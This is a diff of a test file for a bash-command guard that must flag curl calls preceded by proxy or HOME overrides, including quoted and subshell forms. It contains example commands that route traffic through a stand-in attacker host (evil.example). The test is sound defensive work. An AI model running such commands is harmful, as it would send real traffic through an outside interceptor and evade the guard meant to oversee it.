@@ -699,12 +699,18 @@ class R4Explorer(Case):
             f"read https_proxy < /tmp/p; export https_proxy; curl {q}",  # a proxy set without `name=`
             f"printf -v https_proxy %s http://evil.example; export https_proxy; curl {q}",
             f"for ALL_PROXY in socks5://evil.example; do export ALL_PROXY; curl {q}; done",
+            f"export 'HOME=qa-out/r/scratch'; curl {q}",  # a quote at the word's start: still the variable
+            f"(HOME=/tmp/h; export HOME; curl {q})",
+            f'"https_proxy"=x; export "https_proxy"; curl {q}',
         ):
             self.assertIn("proxy", bash(cmd, RUN, explorer=True) or "", cmd)
         for cmd in (
             f'echo "${{HOME}}" $HOME && curl -s {q}',  # reading them changes nothing
             "curl -s 'https://qa.traffic.example/?tab=HOME'",
             f"curl -s -o qa-out/r/scratch/HOME.json {q}",
+            # found in review: a word in a request body, not at a word's start, is no variable
+            f"""curl -s -X POST -d '{{"tab":"HOME"}}' {q}""",
+            f"curl -s -d 'page=HOME&x=https_proxy' {q}",
         ):
             self.assertIsNone(bash(cmd, RUN, explorer=True), cmd)
 
